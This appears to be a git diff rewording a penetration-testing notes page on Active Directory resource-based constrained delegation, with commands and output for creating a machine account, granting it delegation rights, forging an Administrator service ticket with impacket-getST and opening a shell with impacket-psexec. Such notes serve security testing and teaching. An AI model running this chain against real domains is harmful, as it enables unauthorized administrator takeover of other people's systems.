@@ -4,9 +4,13 @@
 
 ### Resource-based constrained (RBCD)
 
-**Scenario:** You found SQL injection in a web application and compromised user with `SeImpersonatePrivilege`. Using RBCD attacks, we can **LPE** to be an Administrator.
+**Scenario:** You have identified a SQL injection vulnerability in a web application, allowing you to compromise a user with `SeImpersonatePrivilege`. Leveraging **Resource-Based Constrained Delegation (RBCD)** attacks, you can escalate privileges to become an Administrator.
 
-Use PowerView.py to check for `MachineAccountQuota`, create a computer account and set the object ACL for targeted account with RBCD rights.
+Using PowerView.py, perform the following steps to achieve privilege escalation:
+
+- Retrieve information about the MachineAccountQuota property.
+- Create a computer account (e.g., POC113)
+- Set the object ACL for the targeted account with RBCD rights.
 
 ```powershell
 └─$ export KRB5CCNAME=ticket.ccache
@@ -27,7 +31,7 @@ PV > Add-DomainObjectAcl -TargetIdentity SQL01 -PrincipalIdentity POC113 -Rights
 [2024-01-17 21:17:24] CN=POC113,CN=Computers,DC=domain,DC=local can now impersonate users on SQL03$ via S4U2Proxy
 ```
 
-Check if **POC113** inside value of properties `msDS-AllowedToActOnBehalfOfOtherIdentity` in **SQL03**
+- Check for the presence of **POC113** within the value of the `msDS-AllowedToActOnBehalfOfOtherIdentity` property
 
 ```cs
 (LDAP)-[10.10.10.10]-[DOMAIN\SQL03$]
@@ -37,7 +41,7 @@ msDS-AllowedToActOnBehalfOfOtherIdentity     : DOMAIN\POC113$
 ...
 ```
 
-Use `impacket-getST` to request a Service Ticket and save it as ccache with `-impersonate` Administrator.
+- Use `impacket-getST` to request a Service Ticket and save it as ccache with `-impersonate` Administrator.
 
 ```cs
 └─$ unset KRB5CCNAME
@@ -52,7 +56,7 @@ Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
 [*] Saving ticket in Administrator.ccache
 ```
 
-Get a shell using `impacket-psexec`
+- Obtain a shell using `impacket-psexec`
 
 ```cs
 └─# KRB5CCNAME=Administrator.ccache proxychains4 -q impacket-psexec Administrator@SQL03.DOMAIN.LOCAL -k -no-pass
